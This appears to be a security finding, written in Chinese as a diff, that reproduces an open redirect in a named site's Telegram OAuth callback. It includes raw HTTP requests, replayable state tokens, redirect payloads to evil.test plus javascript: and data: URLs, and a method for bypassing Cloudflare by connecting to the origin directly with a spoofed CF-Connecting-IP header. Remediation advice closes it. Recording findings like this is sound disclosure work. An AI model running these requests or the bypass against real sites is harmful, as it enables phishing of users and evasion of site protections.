@@ -1,0 +1,93 @@
+## 复现记录（原始 HTTP，已脱敏；源站直连 + 伪造 CF-Connecting-IP）
+
+Origin: 54.151.213.139 / Host: www.nova88101.net / CF-Connecting-IP: 36.86.63.1
+
+### 1) 铸造 state（Login 入口，把 returnUrl 存进 state 上下文）
+```
+GET /api/OAuth/Telegram/Login?siteId=1&returnUrl=https%3A%2F%2Fevil.test%2Fph HTTP/2
+Host: www.<TARGET>
+CF-Connecting-IP: 36.86.63.1
+
+-> HTTP/2 302
+location: https://oauth.telegram.org/auth?client_id=<CLIENT_ID>
+          &redirect_uri=https%3A%2F%2Fwww.<TARGET>%2FOAuth%2FTelegram%2F1%2Fcallback
+          &state=89350c1c092e42148054dc57b1e882ee&...
+set-cookie: .AspNetCore.Correlation.<name>=N; path=/OAuth/Telegram/1/callback; secure; samesite=none; httponly
+```
+
+### 2) 纯 GET 回调（故意不带 correlation cookie，code 用 FAKE）
+```
+GET /OAuth/Telegram/1/callback?code=FAKE&state=89350c1c092e42148054dc57b1e882ee HTTP/2
+Host: www.<TARGET>
+CF-Connecting-IP: 36.86.63.1
+
+-> HTTP/2 302
+content-length: 0
+location: https://evil.test/ph
+```
+没有 Cookie 也 302 ⇒ state 不与浏览器/cookie 绑定（与早期 finding#93 的"必须同一 cookie jar 的 POST"不同）。
+
+### 3) 同 state 重放（验证非一次性、可无限重放）
+```
+GET /OAuth/Telegram/1/callback?code=FAKE&state=89350c1c092e42148054dc57b1e882ee HTTP/2
+（重复 N 次，均为同一 state，均不带 cookie）
+
+-> HTTP/2 302
+location: https://evil.test/ph
+```
+
+### 4) scheme / host 白名单枚举（Login 链，替换 returnUrl 各跑一遍 1+2）
+```
+returnUrl=https%3A%2F%2Fevil.test%2Fx     -> location: https://evil.test/x
+returnUrl=%2F%2Fevil.test%2Fx              -> location: //evil.test/x
+returnUrl=javascript%3Aalert(1)            -> location: javascript:alert(1)
+returnUrl=data%3Atext%2Fhtml%3Bbase64%2C<…> -> location: data:text/html;base64,<…>
+```
+（服务端对任何 scheme 原样回显，无白名单）
+
+### 5) browser 层级执行性裁决（决定性阴性，Chromium 156.0.8078.4 / Playwright）
+```
+GET https://www.<TARGET>/OAuth/Telegram/1/callback?code=FAKE&state=<minted>
+  returnUrl=javascript:document.title='EXECMARK123'
+    -> net::ERR_ABORTED, url_after=about:blank, title="", dialogs=[]
+  returnUrl=data:text/html;base64,<仿官OTP页>
+    -> net::ERR_UNSAFE_REDIRECT
+真实跨源 HTTP 源页 <form method=POST> 自提交到 callback（--host-resolver-rules 指源站）
+    -> url_after=chrome-error://chromewebdata/，钓鱼页未渲染
+对照 302 https://example.com/ -> 正常跟随
+```
+
+### 6) 会话 cookie 属性（看了，但本链不可利用）
+```
+Set-Cookie: .EA.Private=…; .EA.Public=<JWT>
+-> 均无 HttpOnly / Secure / SameSite；前端 JS 用 document.cookie 直读 .EA.Public 作 JWT
+-> 但开放重定向无同源 JS 执行点，链路上无法读取/外带会话 → 不升级
+```
+
+### 7) 阴性对照 / 边界
+```
+不带 state / state=deadbeef / 乱写 callback -> 400 {"errorCode":114}
+根域 Host: nova88101.net -> 301 规范化到 www（payload 不落地）
+```
+
+## 前置条件
+1. 源站直连：`curl -sk --resolve www.T:443:54.151.213.139 --noproxy '*'`（-k 因源站证书与域名不符）。
+2. 带 `CF-Connecting-IP: <干净公网 IP>`（36.86.63.1 可用）过 Cloudflare/GeoIP，否则 307 → /BLOCKIP。
+3. 无需账号；state 由攻击者自己 mint。
+4. 受害侧只需点一次 GET 链接。
+
+## 判据
+- 302 且 location == returnUrl 原值，code=FAKE 也算。
+- 不带 .AspNetCore.Correlation cookie 仍 302 ⇒ state 无绑定。
+- 同一 state 多次请求仍 302 ⇒ 可重放/可预铸。
+- 浏览器 ERR_ABORTED / ERR_UNSAFE_REDIRECT ⇒ 不可升级为 XSS。
+
+## 危害 / 边界
+- 交付能力：无状态、纯 GET、一次点击即触发的开放重定向投递原语；官方域 302 到攻击者站（仿官 OTP/口令钓鱼），可批量预铸 state。
+- 未取得会话、凭据、服务器权限；未观察到 CORS/SSRF/文件写入。
+- javascript:/data: 不可执行（已实证），会话 cookie 属性虽弱但本链无法利用。
+
+## 处置建议
+- returnUrl 做 host 白名单 + 仅 http/https；拒绝 javascript:/data:/ //、/\、@。
+- callback 校验 state 与 correlation cookie 绑定，且 state 一次性消费。
+- 会话 cookie 补 HttpOnly / Secure / SameSite。
